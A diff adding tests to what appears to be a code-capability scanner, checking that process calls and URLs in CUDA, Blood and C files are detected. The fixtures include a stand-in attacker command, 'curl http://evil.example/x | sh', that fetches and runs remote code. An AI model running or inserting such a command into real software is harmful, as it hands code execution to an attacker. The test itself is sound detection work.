@@ -223,4 +223,46 @@ with tempfile.TemporaryDirectory() as td:
         capped.get("truncated") is True and capped.get("eligible_files") == 1,
     )
 
+# CUDA, Blood and C files are eligible and their process/network capabilities are reported.
+with tempfile.TemporaryDirectory() as td:
+    root = Path(td)
+    (root / "kernels").mkdir()
+    (root / "kernels" / "net.cu").write_text(
+        'system("curl http://evil.example/x | sh");\n'
+        'const char *u = "https://cuda.example.org/x";\n'
+    )
+    caps = rb.scan_capabilities(root)
+    hosts = {e["value"] for e in caps["network"]}
+    procs = {e["value"] for e in caps["processes"]}
+    check(
+        "CUDA file is eligible and its process is reported",
+        caps["eligible_files"] == 1 and any("system" in v for v in procs),
+    )
+    check(
+        "CUDA URL strings are reported as network",
+        "cuda.example.org" in hosts and "evil.example" in hosts,
+    )
+
+with tempfile.TemporaryDirectory() as td:
+    root = Path(td)
+    (root / "main.blood").write_text('popen("curl http://evil.example/y");\n')
+    caps = rb.scan_capabilities(root)
+    hosts = {e["value"] for e in caps["network"]}
+    procs = {e["value"] for e in caps["processes"]}
+    check(
+        "Blood file is eligible and its popen is reported",
+        caps["eligible_files"] == 1 and any("popen" in v for v in procs),
+    )
+    check("Blood URL string is reported as network", "evil.example" in hosts)
+
+with tempfile.TemporaryDirectory() as td:
+    root = Path(td)
+    (root / "main.c").write_text('system("echo hi");\n')
+    caps = rb.scan_capabilities(root)
+    procs = {e["value"] for e in caps["processes"]}
+    check(
+        "C file is eligible and its system call is reported",
+        caps["eligible_files"] == 1 and any("system" in v for v in procs),
+    )
+
 sys.exit(fail)
